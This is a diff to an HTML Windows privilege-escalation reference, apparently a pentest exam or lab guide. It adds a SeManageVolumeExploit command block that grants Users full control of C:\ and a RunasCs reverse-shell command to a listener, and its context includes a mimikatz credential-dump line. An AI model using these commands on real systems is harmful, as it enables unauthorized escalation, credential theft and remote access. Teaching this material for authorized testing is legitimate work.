@@ -1824,7 +1824,7 @@ current context?</p>
 <tr><td><code>SeDebugPrivilege</code></td><td>Open/debug other processes — <code>whoami /priv | findstr SeDebug</code>, then <code>tasklist /v</code> and a process-handle test on a non-LSASS process first (see 13.7 / AD 9.6 LSASS gate).</td></tr>
 <tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Take ownership of an object — validate on a test file you created, then check the ACL change with <code>icacls</code>.</td></tr>
 <tr><td><code>SeLoadDriverPrivilege</code></td><td>Load a kernel driver — requires a signed driver. <code>sc create</code> needs admin, which a low-priv user does not have, so do NOT validate that way. Non-admin check instead: is a vulnerable signed driver actually present? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — no third-party/unsigned driver = no path, whatever the privilege says.</td></tr>
-<tr><td><code>SeManageVolumePrivilege</code></td><td>Manage volume / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> succeed for ordinary users, so they prove nothing. No reliable low-priv validation — park unless another primitive exists.</td></tr>
+<tr><td><code>SeManageVolumePrivilege</code></td><td>Volume security-descriptor rewrite — the privilege itself in <code>whoami /priv</code> is the signal, even when Disabled (a program can enable it). It gates <code>FSCTL_SD_GLOBAL_CHANGE</code> on the volume, which can rewrite security descriptors volume-wide (public tool <code>SeManageVolumeExploit</code> by CsEnox), e.g. granting <code>BUILTIN\Users</code> Full Control over <code>C:\</code> — prove it with <code>icacls C:\</code> / <code>icacls C:\Windows</code> before/after, then continue via a writable location a SYSTEM process loads from (DLL replacement/hijack class, 13.10). <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> succeed for ordinary users, so they prove nothing. Noisy and destructive to ACLs volume-wide — record the baseline <code>icacls</code> first, exam/lab only (full block in Sensitive Privilege Abuse below).</td></tr>
 <tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Create symbolic links — validate with <code>mklink</code> on a test path, then check whether a privileged process follows it (pspy/Procmon for a privileged process opening the link path). Creating the link alone proves only the privilege.</td></tr>
 </tbody></table>
 <span id="ref-13-20-sensitive-privilege-abuse"></span>
@@ -1883,6 +1883,24 @@ sekurlsa::logonpasswords
 #   3. Trigger the driver's vulnerable IOCTL with the matching exploit for
 #      THIS driver version — no generic trigger is recorded in this file.
 #   4. Cleanup: sc stop Capcom; sc delete Capcom; remove the driver file.
+
+# ── SeManageVolumePrivilege → volume ACL rewrite ──
+# Signal: privilege listed in whoami /priv, even Disabled — a program
+# can enable it (EnableAllTokenPrivs class); the tool enables it itself.
+# It gates FSCTL_SD_GLOBAL_CHANGE: security descriptors rewritten
+# volume-wide (SeManageVolumeExploit by CsEnox), e.g. BUILTIN\Users
+# gets Full Control over C:\. Noisy/destructive — exam/lab only.
+whoami /priv | findstr SeManageVolumePrivilege
+icacls C:\
+icacls C:\Windows
+# Record that baseline FIRST — the ACL change is not easily undone;
+# note the baseline and the change in your report/evidence.
+.\SeManageVolumeExploit.exe
+icacls C:\
+icacls C:\Windows
+# Proof: BUILTIN\Users now shows (F) where the baseline did not. Then
+# pivot: a writable location a SYSTEM process loads from — the DLL
+# replacement/hijack class in 13.10. fsutil/Get-Volume prove nothing.
 </code></pre>
 </details>
 <details id="ref-13-6-dpapi-credential-stores">
@@ -1955,6 +1973,19 @@ cmdkey /list:DOMAIN   # per-target listing (cmdkey /list alone covers only the c
 runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
 </code></pre>
 <p>Use only when the exact account and permitted execution context are established. Verify the resulting identity with <code>whoami</code> and <code>whoami /all</code>; do not infer elevated privileges from a successful process launch. Avoid entering passwords in command-line arguments or saving privileged credentials unnecessarily.</p>
+<h3>Known password, non-interactive shell — <code>RunasCs</code></h3>
+<p>Plain <code>runas</code> prompts for the password interactively; in a non-interactive shell (reverse shell, WinRM, service context) that prompt hangs or fails, so a password you already know cannot be entered. <code>RunasCs</code> takes the password as an argument instead and works from that same shell. Validate first with <code>whoami /all</code>, prove the new identity and its privileges, and only then take a shell — listener first. This is local execution as another identity on this host; validating the same credential against a remote service is the Evil-WinRM / impacket-wmiexec path, and the one-line decision row for this tool lives with the other decision rows in the AD / Windows Fallback Toolbox.</p>
+<pre class="ref-code"><code class="language-cmd"># Validate first — harmless command, prove identity + privileges:
+.\RunasCs.exe $AUTH_USER "$AUTH_PASS" "cmd /c whoami /all" -d $DOMAIN
+# Reverse shell as that user — Kali listener FIRST, then:
+.\RunasCs.exe $AUTH_USER "$AUTH_PASS" cmd.exe -r $LHOST:$LPORT -d $DOMAIN
+# Local account: omit -d, or use the hostname as the domain value.
+# Quoting trap: in cmd.exe single quotes are literal — '$AUTH_PASS'
+# would make the quotes part of the password. Use double quotes.
+# --bypass-uac exists for local-admin UAC-filtered tokens; use it
+# only when whoami /all shows the filtered token, not by default.
+</code></pre>
+<p>Caution: the password sits in the command line, visible in the process list — exam/lab use, and record it as exposed in your notes. <code>$AUTH_USER</code>, <code>$AUTH_PASS</code>, <code>$DOMAIN</code>, <code>$LHOST</code> and <code>$LPORT</code> are placeholders: type the real values on Windows, they do not expand there.</p>
 <h3>Credential escalation decision points</h3>
 <ul>
 <li>[ ] Is the credential store accessible to the current user?</li>
